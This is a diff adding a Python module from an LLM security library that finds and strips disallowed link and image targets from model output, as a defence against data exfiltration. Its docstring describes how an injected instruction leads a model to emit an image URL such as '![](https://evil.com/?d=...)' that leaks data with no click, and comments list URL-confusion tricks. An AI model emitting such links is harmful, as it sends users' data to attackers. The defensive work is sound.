@@ -1,0 +1,758 @@
+"""LLM05 — data exfiltration through links and images in model output.
+
+An injected instruction can make the model write ``![](https://evil.com/?d=...)``.
+The chat client loads the image by itself, and the data in the URL is gone
+without a click. Links do the same when somebody clicks them.
+
+The defence is not to recognise the attack but to decide where the output may
+point: every target has to pass a :class:`~soweak.output.URLAllowlist`.
+:class:`MarkdownLinkDetector` reports the targets that don't, and
+:func:`link_guard_enforcer` takes them out.
+
+Example::
+
+    from soweak import Pipeline, PolicyBuilder, URLAllowlist
+    from soweak.egress import link_guard_enforcer
+
+    allowlist = URLAllowlist(
+        schemes=frozenset({"https"}), hosts=frozenset({"docs.example.com"})
+    )
+    pipeline = Pipeline(
+        PolicyBuilder().on_output("links").enforce(link_guard_enforcer(allowlist)).build()
+    )
+
+Markdown renderers disagree about edge cases, so when a target can be read in
+more than one way every reading has to be allowed. Code blocks are checked like
+other text, for the same reason. Relative links and ``#fragments`` always pass.
+
+What this does not do:
+
+* An allowed host that redirects, proxies or records requests still leaks. List
+  hosts you control, not ones where anybody can open an account.
+* It is not an HTML sanitizer. It looks at the attributes that load or open a
+  URL; scripts and CSS escapes are not interpreted. If the output is rendered
+  as raw HTML, use :func:`~soweak.output.sanitize_html` as well.
+* Text that is no link in Markdown is left alone: bare e-mail addresses, and
+  domains without ``http://`` or ``www.``, which some chat clients still turn
+  into links.
+"""
+
+from __future__ import annotations
+
+import html
+import re
+import unicodedata
+from bisect import bisect_right
+from collections import Counter
+from collections.abc import Iterable, Iterator
+from dataclasses import dataclass
+
+
+from soweak.core.detector import Detector, Signal
+from soweak.core.types import Boundary, Context, OwaspCategory, Payload, Severity
+from soweak.enforcers import TransformEnforcer
+from soweak.output import URLAllowlist
+
+#: What replaces a link whose text is the URL itself.
+LINK_REMOVED = "[link removed]"
+
+# ---------------------------------------------------------------------------
+# Is one target allowed?
+# ---------------------------------------------------------------------------
+
+# Only these end a target. Other Unicode spaces can be part of a URL, and
+# reading the longer target is the strict choice.
+_WS = r"[ \t\r\n\f\v]"
+_ENTITY = (
+    r"&(?:#0*\d{1,7}(?!\d);?|#[xX]0*[0-9a-fA-F]{1,6}(?![0-9a-fA-F]);?|[A-Za-z][A-Za-z0-9]{1,31};?)"
+)
+_ENTITIES = re.compile(_ENTITY)
+_ENTITIES_AND_ESCAPES = re.compile(r"\\[!-/:-@\[-`{-~]|" + _ENTITY)
+
+_SCHEME = re.compile(r"([A-Za-z][A-Za-z0-9+.\-]*):")
+#: Browsers read "https:evil.com" and "https:\\evil.com" as "https://evil.com".
+_WEB_SCHEMES = frozenset({"http", "https", "ftp", "ws", "wss"})
+_KNOWN_SCHEMES = _WEB_SCHEMES | {
+    "blob",
+    "data",
+    "file",
+    "javascript",
+    "mailto",
+    "sms",
+    "tel",
+    "vbscript",
+}
+_AUTHORITY = re.compile(
+    r"(?:[^@]*@)?(?:[\w\-]+(?:\.[\w\-]+)*\.?|\[[0-9a-fA-F:.]+\])(?::\d*)?",
+)
+_C0_AND_SPACE = "".join(map(chr, range(33)))
+
+#: No scheme and no host can follow a beginning like this.
+_RELATIVE = re.compile(r"/?[\w+.\-]*[^\w+.\-:/\\&\s\x00-\x1f]")
+#: A target is judged by its beginning, so that many overlapping targets stay
+#: cheap. If this much text doesn't settle where it points, it is refused.
+_HEAD = 2048
+
+
+def _decode(match: re.Match[str]) -> str:
+    """The character behind one backslash escape or HTML character reference."""
+    ref = match.group()
+    if ref[0] == "\\":
+        return ref[1]
+    if ref[1] == "#":
+        digits = ref[2:].rstrip(";")
+        # Not html.unescape(ref): int() refuses very long runs of digits.
+        value = int(digits[1:].lstrip("0") or "0", 16) if digits[0] in "xX" else None
+        ref = f"&#{value if value is not None else int(digits.lstrip('0') or '0')};"
+    return html.unescape(ref)
+
+
+def _allowed(
+    text: str, start: int, end: int, allowlist: URLAllowlist, markdown: bool = True
+) -> bool:
+    """True if ``text[start:end]`` is relative or allowed, however it is read."""
+    if _RELATIVE.match(text, start, end):
+        return True
+    head = text[start : min(end, start + _HEAD)]
+    cut = end - start > _HEAD
+    readings = {_ENTITIES.sub(_decode, head)}
+    if markdown:
+        readings.add(_ENTITIES_AND_ESCAPES.sub(_decode, head))
+    return all(_reading_allowed(r, allowlist, cut) for r in readings)
+
+
+def _reading_allowed(url: str, allowlist: URLAllowlist, cut: bool) -> bool:
+    # What a browser does before it parses a URL.
+    url = re.sub(r"[\t\r\n]", "", url).strip(_C0_AND_SPACE).strip()
+    scheme = _SCHEME.match(url)
+    if scheme and scheme.group(1).lower() not in _WEB_SCHEMES:
+        return _is_safe(allowlist, url)
+    rest = url[scheme.end() :] if scheme else url
+    rest = rest.replace("\\", "/")
+    if not scheme and not rest.startswith("//"):
+        return not cut or bool(_RELATIVE.match(rest))
+    rest = rest.lstrip("/")
+    if not rest and not scheme:
+        return cut is False
+    # An odd character in the host is where URL parsers start to disagree.
+    if not _AUTHORITY.fullmatch(re.split(r"[/?#]", rest, maxsplit=1)[0]):
+        return False
+    schemes = (scheme.group(1),) if scheme else ("https", "http")
+    return any(_is_safe(allowlist, f"{s}://{rest}") for s in schemes)
+
+
+def _is_safe(allowlist: URLAllowlist, url: str) -> bool:
+    try:
+        return allowlist.is_safe(url)
+    except ValueError:
+        return False
+
+
+def _is_opaque(text: str, start: int, end: int) -> bool:
+    """True for ``word:rest``, which is more often a log line than a link."""
+    scheme = _SCHEME.match(_ENTITIES_AND_ESCAPES.sub(_decode, text[start : min(end, start + 64)]))
+    return scheme is not None and scheme.group(1).lower() not in _WEB_SCHEMES
+
+
+# ---------------------------------------------------------------------------
+# Finding targets
+# ---------------------------------------------------------------------------
+
+
+_Edit = tuple[int, int, str]  # replace text[start:end] with the string
+
+
+@dataclass
+class _Tag:
+    start: int
+    end: int
+    name: str
+
+
+@dataclass
+class _Finding:
+    """A disallowed target, and the edits that take it out."""
+
+    start: int
+    end: int
+    kind: str
+    loads: bool  # fetched by the renderer itself, without a click
+    edits: list[_Edit]
+    tag: _Tag | None = None  # the HTML tag that is removed with it
+
+
+@dataclass
+class _Inline:
+    """The ``](target`` of an inline link or image."""
+
+    close: int  # position of the "]"
+    start: int
+    end: int
+
+
+_TOKEN = re.compile(rf"\\[\s\S]|\]\({_WS}*|[\[\]()]|{_WS}+")
+_ANGLE = re.compile(r"<((?:[^<>\r\n\\]|\\.)*)>")
+_TITLE = r"""(?:"(?:[^"\\]|\\[\s\S])*"|'(?:[^'\\]|\\[\s\S])*'|\((?:[^()\\]|\\[\s\S])*\))"""
+_LINK_END = re.compile(rf"(?:{_WS}+{_TITLE})?{_WS}*\)")
+_DEFINITION_GAP = re.compile(r"[ \t]*(?:\r\n?|\n)?[ \t>]*")
+_DEFINITION_END = re.compile(rf"(?:{_WS}+{_TITLE})?[ \t]*(?=[\r\n]|\Z)")
+_LINE_PREFIX = re.compile(r"(?:\A|[\r\n])[ \t>*+\-\d.)]*\Z")
+_SPACE = re.compile(_WS)
+
+_AUTOLINK = re.compile(r"<([A-Za-z][A-Za-z0-9+.\-]{1,31}):[^\x00-\x20<>]*>")
+
+_ATTRIBUTE = re.compile(
+    r"""(?<=[\s"'/])(?:xlink:)?(src|href|srcset|imagesrcset|poster|background|data|action"""
+    r"""|formaction|ping|cite|longdesc|lowsrc|dynsrc|content)\s*=\s*"""
+    r"""("[^"]*"|'[^']*'|["'][^>]*|[^\s>]+)""",
+    re.IGNORECASE,
+)
+_REFRESH = re.compile(r"url\s*=\s*['\"]?", re.IGNORECASE)
+_CSS_URL = re.compile(r"""(?<!\w)url\(\s*("[^"]*"|'[^']*'|[^()\s]*)""", re.IGNORECASE)
+_TAG_START = re.compile(r"<([A-Za-z][^\s/<>\"'=]*)")
+_TAG_CLOSE = re.compile(r"</([A-Za-z][^\s/<>]*)[^<>]*>")
+_TAG_SYNTAX = re.compile("[<>\"']")
+#: Attributes that wait for a click; every other one loads by itself.
+_CLICK_ATTRIBUTES = frozenset({"action", "formaction", "ping", "cite", "longdesc"})
+
+_BARE = re.compile(r"(https?|ftp)://|(?<![\w./@\-])www\.(?=\w)", re.IGNORECASE)
+_BARE_AUTHORITY = re.compile(r"[^ \t\r\n\f\v<>/?#\\]{0,1024}")
+_BARE_HOST = re.compile(r"([\w\-]+(?:\.[\w\-]+)*|\[[0-9a-fA-F:.]+\])(:\d+)?")
+_BARE_STOP = re.compile(r"[ \t\r\n\f\v<>\"`|]")
+_BARE_DELIMITER = re.compile(r"[ \t\r\n\f\v<>\"`|()\[\]]")
+#: After these, a second URL is still part of the first ("?next=https://...").
+_INSIDE_URL = re.compile(r"[A-Za-z0-9_=/&?#:%+\-.~@$!,;]")
+
+
+class _Scanner:
+    """Finds every target in one text.
+
+    Each kind of target is looked for over the whole text on its own, rather
+    than by parsing the document: that way a stray quote or bracket, which
+    renderers treat differently, can't hide what follows it.
+    """
+
+    def __init__(self, text: str, allowlist: URLAllowlist) -> None:
+        self.text = text
+        self.allowlist = allowlist
+        self.findings: list[_Finding] = []
+        self._good: list[tuple[int, int]] = []  # targets that were checked and are fine
+        self._bad: list[tuple[int, int]] = []
+
+        self._opens: dict[int, int] = {}  # "]" -> its "["
+        self._maybe_image: set[int] = set()  # "]" that could close an image
+        self._labels: list[tuple[int, int]] = []  # brackets without brackets inside
+        self._inline: list[_Inline] = []
+
+        self._read_brackets()
+        links = self._inline_links()
+        self._references(links)
+        self._autolinks()
+        self._html()
+        self._bare_urls()
+        self.findings.sort(key=lambda f: (f.start, f.end))
+
+    def _check(self, start: int, end: int, markdown: bool = True) -> bool:
+        return self._note(start, end, _allowed(self.text, start, end, self.allowlist, markdown))
+
+    def _note(self, start: int, end: int, ok: bool) -> bool:
+        (self._good if ok else self._bad).append((start, end))
+        return ok
+
+    # --- Markdown ------------------------------------------------------------
+
+    def _read_brackets(self) -> None:
+        """Match brackets and parentheses in one pass."""
+        text = self.text
+        opened: list[tuple[int, bool]] = []
+        images = 0  # how many of ``opened`` start an image
+        last_open = -1  # the last bracket, if it was a "["
+        parens: list[_Inline | None] = []
+
+        def end_targets(pos: int) -> None:
+            for inline in parens:
+                if inline is not None:
+                    inline.end = pos
+            parens.clear()
+
+        for match in _TOKEN.finditer(text):
+            token, pos = match.group(), match.start()
+            first = token[0]
+            if first == "\\":
+                continue
+            if first == "[":
+                is_image = text[pos - 1 : pos] == "!"
+                opened.append((pos, is_image))
+                images += is_image
+                last_open = pos
+            elif first == "]":
+                if images or not opened:
+                    self._maybe_image.add(pos)
+                if opened:
+                    start, was_image = opened.pop()
+                    images -= was_image
+                    self._opens[pos] = start
+                    if start == last_open:
+                        self._labels.append((start, pos))
+                last_open = -1
+                if len(token) > 1:
+                    if len(token) > 2:
+                        end_targets(pos + 2)
+                    inline = _Inline(pos, match.end(), len(text))
+                    self._inline.append(inline)
+                    parens.append(inline)
+            elif first == "(":
+                parens.append(None)
+            elif first == ")":
+                if parens and (target := parens.pop()) is not None:
+                    target.end = pos
+            else:
+                end_targets(pos)
+                if token.count("\n") > 1 or token.count("\r") > 1:
+                    opened.clear()  # a link can't span paragraphs
+                    images = 0
+
+    def _target_at(self, start: int, end: int) -> tuple[int, int, int]:
+        """(start, end, end including brackets) of the target at ``start``."""
+        if self.text[start : start + 1] == "<":
+            if angle := _ANGLE.match(self.text, start):
+                return angle.start(1), angle.end(1), angle.end()
+            return start + 1, end, end
+        return start, end, end
+
+    def _inline_links(self) -> set[int]:
+        """Check ``](target)``. Returns the "]" of every well-formed link."""
+        links = set()
+        for inline in self._inline:
+            start, end, after = self._target_at(inline.start, inline.end)
+            closing = _LINK_END.match(self.text, after)
+            opened = self._opens.get(inline.close)
+            if closing and opened is not None:
+                links.add(inline.close)
+            if self._check(start, end):
+                continue
+            image = opened is not None and self.text[opened - 1 : opened] == "!"
+            if not closing or opened is None:
+                edits = [(start, end, "#")]
+            elif image:
+                edits = [(opened - 1, closing.end(), "")]
+            else:
+                edits = [(opened, opened + 1, ""), (inline.close, closing.end(), "")]
+            image = image or inline.close in self._maybe_image
+            self._add(start, end, "image" if image else "link", image, edits)
+        return links
+
+    def _references(self, links: set[int]) -> None:
+        text = self.text
+        defined: set[str] = set()
+        bad: set[str] = set()
+        definitions: set[int] = set()
+        space = _Next(_SPACE, text)
+        for opened, close in self._labels:
+            if text[close + 1 : close + 2] != ":":
+                continue
+            gap = _DEFINITION_GAP.match(text, close + 2)
+            begin = gap.end() if gap else close + 2
+            start, end, after = self._target_at(begin, space.after(begin))
+            closing = _DEFINITION_END.match(text, after)
+            starts_line = _LINE_PREFIX.search(text[max(0, opened - 64) : opened])
+            well_formed = closing is not None and starts_line is not None and start < end
+            if well_formed:
+                definitions.add(close)
+                defined.add(_label(text[opened + 1 : close]))
+            elif _is_opaque(text, start, end):
+                continue
+            if self._check(start, end):
+                continue
+            definitions.add(close)
+            bad.add(_label(text[opened + 1 : close]))
+            edit = (opened, closing.end(), "") if well_formed and closing else (start, end, "#")
+            self._add(start, end, "definition", False, [edit])
+        if bad:
+            self._reference_uses(links, defined, bad, definitions)
+
+    def _reference_uses(
+        self, links: set[int], defined: set[str], bad: set[str], definitions: set[int]
+    ) -> None:
+        """Report ``[text][label]``, ``[label][]`` and ``[label]``."""
+        text = self.text
+        closes = dict(self._labels)
+        for opened, close in self._labels:
+            if close in links or close in definitions:
+                continue
+            if _label(text[opened + 1 : close]) not in bad:
+                continue
+            end = close + 1
+            following = closes.get(close + 1)
+            if following is not None:
+                label = _label(text[close + 2 : following])
+                if not label:
+                    end = following + 1
+                elif label in defined or label in bad:
+                    continue  # this is the text of the reference after it
+            start, text_end = opened, close
+            if opened - 1 in self._opens:
+                start, text_end = self._opens[opened - 1], opened - 1
+            image = text[start - 1 : start] == "!"
+            if image:
+                start -= 1
+                edits = [(start, end, "")]
+            else:
+                edits = [(start, start + 1, ""), (text_end, end, "")]
+            image = image or text_end in self._maybe_image
+            self._add(start, end, "image" if image else "link", image, edits)
+
+    def _autolinks(self) -> None:
+        inline = {start for start, _ in self._good + self._bad}  # "](<https://...>)"
+        for match in _AUTOLINK.finditer(self.text):
+            # "<std::string>" and "<soap:Body>" look like autolinks too.
+            if match.group(1).lower() not in _KNOWN_SCHEMES and "://" not in match.group():
+                continue
+            start, end = match.start() + 1, match.end() - 1
+            if start not in inline and not self._check(start, end):
+                edits = [(match.start(), match.end(), LINK_REMOVED)]
+                self._add(start, end, "autolink", False, edits)
+
+    # --- HTML ----------------------------------------------------------------
+
+    def _html(self) -> None:
+        text = self.text
+        for match in _CSS_URL.finditer(text):
+            start, end = match.span(1)
+            value = _ENTITIES.sub(_decode, match.group(1)).strip("\"'")
+            if not self._note(start, end, _allowed(value, 0, len(value), self.allowlist, False)):
+                self._add(start, end, "html", True, [(start, end, "#")])
+
+        first_tag = _TAG_START.search(text)
+        if first_tag is None:
+            return
+        tags: list[_Tag] | None = None
+        for match in _ATTRIBUTE.finditer(text, first_tag.end()):
+            start, end = match.span(2)
+            quote = text[start] if text[start] in "\"'" else ""
+            if quote:
+                start += 1
+                end -= end > start and text[end - 1] == quote
+            name = match.group(1).lower()
+            urls = self._attribute_urls(name, text[start:end])
+            if not urls:
+                continue
+            ok = all(_allowed(u, 0, len(u), self.allowlist, False) for u in urls)
+            if self._note(start, end, ok):
+                continue
+            if tags is None:
+                tags = _tags(text)
+            i = bisect_right(tags, match.start(), key=lambda t: t.start) - 1
+            tag = tags[i] if i >= 0 and match.start() < tags[i].end else None
+            click = name in _CLICK_ATTRIBUTES or (
+                name == "href" and tag is not None and tag.name in ("a", "area")
+            )
+            edit = (tag.start, tag.end, "") if tag else (start, end, "" if quote else '""')
+            self._add(start, end, "html", not click, [edit], tag)
+
+    @staticmethod
+    def _attribute_urls(name: str, value: str) -> list[str]:
+        if name in ("srcset", "imagesrcset"):
+            return re.split(r"[\s,]+", _ENTITIES.sub(_decode, value))
+        if name == "ping":
+            return _ENTITIES.sub(_decode, value).split()
+        if name == "content":  # <meta http-equiv="refresh" content="0; url=...">
+            return _REFRESH.split(_ENTITIES.sub(_decode, value))[1:]
+        return [value]
+
+    # --- bare URLs -----------------------------------------------------------
+
+    def _bare_urls(self) -> None:
+        """Find what a linkifier would turn into a link.
+
+        Some of them look at the text after character references and escapes
+        have been resolved, so this does too.
+        """
+        view, offsets = _resolved(self.text)
+        good, bad = _Cover(self._good), _Cover(self._bad)
+        good_starts = {start for start, _ in self._good}
+        stop = _Next(_BARE_STOP, view)
+        for match in _BARE.finditer(view):
+            at = match.start()
+            start = offsets[at] if offsets else at
+            if bad.covers(start) or start in good_starts:
+                continue
+            if good.covers(start) and at and _INSIDE_URL.match(view[at - 1]):
+                continue
+            host_at = match.end() if match.group(1) else at
+            host_end = self._bare_host(view, host_at, match.group(1))
+            if host_end is None:
+                end = _bare_end(view, at)
+                end = offsets[end] if offsets else end
+                bad.add(start, end)
+                self._add(start, end, "url", False, [(start, end, LINK_REMOVED)])
+                continue
+            if view[host_end : host_end + 1] in ("/", "?", "#"):
+                host_end = stop.after(at)
+            good.add(start, offsets[host_end] if offsets else host_end)
+
+    def _bare_host(self, view: str, at: int, scheme: str | None) -> int | None:
+        """The end of the host at ``at`` if it is allowed."""
+        found = _BARE_AUTHORITY.match(view, at)
+        authority = found.group() if found else ""
+        match = _BARE_HOST.match(authority)
+        if match is None:
+            return None
+        host, port = match.group(1), match.group(2) or ""
+        if not port:
+            host = host.rstrip("_-")
+        # A linkifier may read on: 'https://ok.com"@evil.com', "https://ok.com'.evil.com".
+        rest = unicodedata.normalize("NFKC", authority[len(host) + len(port) :])
+        if "@" in rest or re.search(r"[.\u3002][\w\-]{2,}\W*\Z", rest.split(":")[0]):
+            return None
+        schemes = (scheme,) if scheme else ("https", "http")
+        if any(_is_safe(self.allowlist, f"{s}://{host}{port}/") for s in schemes):
+            return at + len(host) + len(port)
+        return None
+
+    # --- results -------------------------------------------------------------
+
+    def _add(
+        self,
+        start: int,
+        end: int,
+        kind: str,
+        loads: bool,
+        edits: list[_Edit],
+        tag: _Tag | None = None,
+    ) -> None:
+        self.findings.append(_Finding(start, end, kind, loads, edits, tag))
+
+
+class _Next:
+    """The next match of a pattern, for positions asked in ascending order."""
+
+    def __init__(self, pattern: re.Pattern[str], text: str) -> None:
+        self._pattern, self._text = pattern, text
+        self._from, self._found = 0, -1
+
+    def after(self, pos: int) -> int:
+        if not self._from <= pos <= self._found:
+            match = self._pattern.search(self._text, pos)
+            self._from, self._found = pos, match.start() if match else len(self._text)
+        return self._found
+
+
+class _Cover:
+    """Whether a position lies in one of the spans, asked in ascending order."""
+
+    def __init__(self, spans: list[tuple[int, int]]) -> None:
+        self._spans = sorted(spans)
+        self._next = 0
+        self._end = 0
+
+    def add(self, start: int, end: int) -> None:
+        self._end = max(self._end, end)
+
+    def covers(self, pos: int) -> bool:
+        while self._next < len(self._spans) and self._spans[self._next][0] <= pos:
+            self._end = max(self._end, self._spans[self._next][1])
+            self._next += 1
+        return pos < self._end
+
+
+def _label(label: str) -> str:
+    """Reference labels match regardless of case and line breaks."""
+    label = re.sub(r"[\r\n][ \t>]*", " ", label)
+    return " ".join(label.split()).lower().upper().casefold()
+
+
+def _resolved(text: str) -> tuple[str, list[int] | None]:
+    """``text`` without escapes, and where each of its characters came from."""
+    if "&" not in text and "\\" not in text:
+        return text, None
+    parts: list[str] = []
+    offsets: list[int] = []
+    pos = 0
+    for match in _ENTITIES_AND_ESCAPES.finditer(text):
+        char = _decode(match)
+        parts += text[pos : match.start()], char
+        offsets.extend(range(pos, match.start()))
+        offsets.extend([match.start()] * len(char))
+        pos = match.end()
+    parts.append(text[pos:])
+    offsets.extend(range(pos, len(text) + 1))
+    return "".join(parts), offsets
+
+
+def _bare_end(view: str, start: int) -> int:
+    """Where a bare URL ends: closing punctuation belongs to the sentence."""
+    depth = {"(": 0, "[": 0}
+    end = len(view)
+    for match in _BARE_DELIMITER.finditer(view, start):
+        char = match.group()
+        if char in depth:
+            depth[char] += 1
+        elif char in ")]":
+            opening = "(" if char == ")" else "["
+            if not depth[opening]:
+                end = match.start()
+                break
+            depth[opening] -= 1
+        else:
+            end = match.start()
+            break
+    url = view[start:end]
+    return start + len(url.rstrip("?!.,:;*_~'"))
+
+
+def _tags(text: str) -> list[_Tag]:
+    """The complete HTML tags in ``text``, honouring quoted attribute values."""
+    syntax = [(m.start(), m.group()) for m in _TAG_SYNTAX.finditer(text)]
+    # ends[i]: where a tag ends when read from syntax[i] on, outside quotes.
+    # Built from the back, so no part of the text is read twice.
+    ends: list[int | None] = [None] * (len(syntax) + 1)
+    after_quote: dict[str, int | None] = {'"': None, "'": None}
+    for i in range(len(syntax) - 1, -1, -1):
+        pos, char = syntax[i]
+        if char in after_quote:
+            closing = after_quote[char]
+            ends[i] = None if closing is None else ends[closing + 1]
+            after_quote[char] = i
+        else:
+            ends[i] = pos + 1 if char == ">" else None
+    positions = [pos for pos, _ in syntax]
+    tags: list[_Tag] = []
+    for match in _TAG_START.finditer(text):
+        if tags and match.start() < tags[-1].end:
+            continue
+        end = ends[bisect_right(positions, match.start())]
+        if end is not None:
+            tags.append(_Tag(match.start(), end, match.group(1).lower()))
+    return tags
+
+
+def _find(text: str, allowlist: URLAllowlist, images_only: bool) -> list[_Finding]:
+    findings = _Scanner(text, allowlist).findings
+    return [f for f in findings if f.loads] if images_only else findings
+
+
+# ---------------------------------------------------------------------------
+# Taking targets out
+# ---------------------------------------------------------------------------
+
+#: Taking a link out can bring together the parts of another one. Honest text
+#: needs one pass; whatever still holds a link after this many was built to.
+_MAX_PASSES = 10
+_LINK_SYNTAX = re.compile(r"[\[\]<>=:/\\&]|www\.", re.IGNORECASE)
+
+
+def _guard(text: str, allowlist: URLAllowlist, images_only: bool) -> str:
+    for _ in range(_MAX_PASSES):
+        findings = _find(text, allowlist, images_only)
+        if not findings:
+            return text
+        text = _apply(text, findings)
+    if _find(text, allowlist, images_only):
+        # Without these characters nothing can be a target.
+        text = _LINK_SYNTAX.sub(" ", text)
+    return text
+
+
+def _apply(text: str, findings: list[_Finding]) -> str:
+    edits = {edit for finding in findings for edit in finding.edits}
+    edits.update(_closing_tags(text, findings))
+    parts: list[str] = []
+    pos = 0
+    for start, end, replacement in sorted(edits, key=lambda e: (e[0], -e[1])):
+        if start >= pos:
+            parts += text[pos:start], replacement
+        pos = max(pos, end)
+    parts.append(text[pos:])
+    return "".join(parts)
+
+
+def _closing_tags(text: str, findings: list[_Finding]) -> Iterator[_Edit]:
+    """One closing tag for each opening tag that is taken out."""
+    opened = sorted({(f.tag.start, f.tag.name) for f in findings if f.tag is not None})
+    if not opened:
+        return
+    pending: Counter[str] = Counter()
+    i = 0
+    for match in _TAG_CLOSE.finditer(text):
+        while i < len(opened) and opened[i][0] < match.start():
+            pending[opened[i][1]] += 1
+            i += 1
+        name = match.group(1).lower()
+        if pending[name]:
+            pending[name] -= 1
+            yield match.start(), match.end(), ""
+
+
+# ---------------------------------------------------------------------------
+# Public API
+# ---------------------------------------------------------------------------
+
+
+class MarkdownLinkDetector(Detector):
+    """Report every link and image target that ``allowlist`` doesn't allow.
+
+    Covers inline and reference links and images, autolinks, bare URLs and raw
+    HTML. Each signal's ``span`` is the target itself; for a use of a reference
+    (``![logo][ref]``) it is the whole construct, because the target is
+    elsewhere. ``metadata["kind"]`` is one of ``image``, ``link``,
+    ``definition``, ``autolink``, ``url`` and ``html``.
+
+    With ``images_only=True`` only targets that a renderer fetches by itself
+    are reported: images, and HTML such as ``<iframe src>``. Links that leak on
+    a click are then left to you.
+    """
+
+    def __init__(
+        self,
+        allowlist: URLAllowlist,
+        images_only: bool = False,
+        name: str = "markdown-links",
+    ) -> None:
+        self._allowlist = allowlist
+        self._images_only = images_only
+        self._name = name
+
+    @property
+    def name(self) -> str:
+        return self._name
+
+    @property
+    def category(self) -> OwaspCategory:
+        return OwaspCategory.LLM05_OUTPUT_HANDLING
+
+    @property
+    def boundaries(self) -> tuple[Boundary, ...]:
+        return (Boundary.OUTPUT, Boundary.STREAM)
+
+    def inspect(self, payload: Payload, ctx: Context) -> Iterable[Signal]:
+        for finding in _find(payload.text, self._allowlist, self._images_only):
+            yield Signal(
+                detector=self._name,
+                category=self.category,
+                severity=Severity.HIGH,
+                message=f"{finding.kind} target is not on the allowlist",
+                span=(finding.start, finding.end),
+                matched_text=payload.text[finding.start : finding.end],
+                metadata={"kind": finding.kind},
+            )
+
+
+def link_guard_enforcer(
+    allowlist: URLAllowlist, images_only: bool = False, name: str = "link-guard"
+) -> TransformEnforcer:
+    """A :class:`~soweak.enforcers.TransformEnforcer` that takes targets out.
+
+    Images that are not allowed disappear, links become their text, and URLs
+    that are their own text become :data:`LINK_REMOVED`. Text without such
+    targets comes back unchanged, and :class:`MarkdownLinkDetector` finds
+    nothing in the result. ``images_only`` means the same as it does there.
+    """
+
+    def _transform(text: str) -> str:
+        return _guard(text, allowlist, images_only)
+
+    return TransformEnforcer(_transform, name=name)
+
+
+__all__ = ["LINK_REMOVED", "MarkdownLinkDetector", "link_guard_enforcer"]
